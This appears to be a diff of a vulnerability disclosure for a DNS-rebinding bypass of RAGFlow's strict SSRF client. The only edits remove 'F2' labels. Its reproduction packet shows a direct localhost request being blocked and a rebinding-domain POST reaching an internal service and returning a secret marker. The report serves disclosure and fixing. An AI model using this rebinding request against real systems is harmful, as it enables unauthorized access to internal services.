@@ -1,4 +1,4 @@
-# RAGFlow shared strict SSRF client DNS rebinding bypass (F2)
+# RAGFlow shared strict SSRF client DNS rebinding bypass
 
 ## Vulnerability Introduction
 
@@ -27,7 +27,7 @@ RAGFlow's model provider requests all use the strict SSRF client returned by `Ge
 ### data packet (local RAGFlow internal/common code; direct private URL blocked, DNS rebinding hits internal)
 
 ```text
-Target: local F2 harness using actual ragflow/internal/common
+Target: local harness using actual ragflow/internal/common
 Code: internal/common/http.go -> GetSSRFHTTPClient() -> strictSSRFTransport.RoundTrip()
 Control: AssertURLSafe("http://127.0.0.1:18081/secret")
 Rebinding URL: POST http://f21797745357.rebind.test:18081/secret
@@ -49,6 +49,6 @@ Internal target: 127.0.0.1:18081 -> text/plain RAGFLOW_F2_INTERNAL_SECRET_OK
     status=200 content_type=text/plain body=RAGFLOW_F2_INTERNAL_SECRET_OK
 ```
 
-![RAGFlow F2 DNS rebinding — direct 127.0.0.1 blocked by AssertURLSafe; DNS #1 93.184.216.34 -> #2 127.0.0.1; GetSSRFHTTPClient POST returned internal secret](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-20-ragflow-f2-rebind.png)
+![RAGFlow DNS rebinding — direct 127.0.0.1 blocked by AssertURLSafe; DNS #1 93.184.216.34 -> #2 127.0.0.1; GetSSRFHTTPClient POST returned internal secret](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-20-ragflow-f2-rebind.png)
 
 The reproduction uses the unmodified `internal/common` package (a Go harness calls `GetSSRFHTTPClient()` directly). A direct request to the internal URL is blocked by `AssertURLSafe`; after the rebinding domain's second resolution returns `127.0.0.1`, the shared SSRF client actually connects to the internal service at `127.0.0.1:18081` and retrieves `RAGFLOW_F2_INTERNAL_SECRET_OK`.
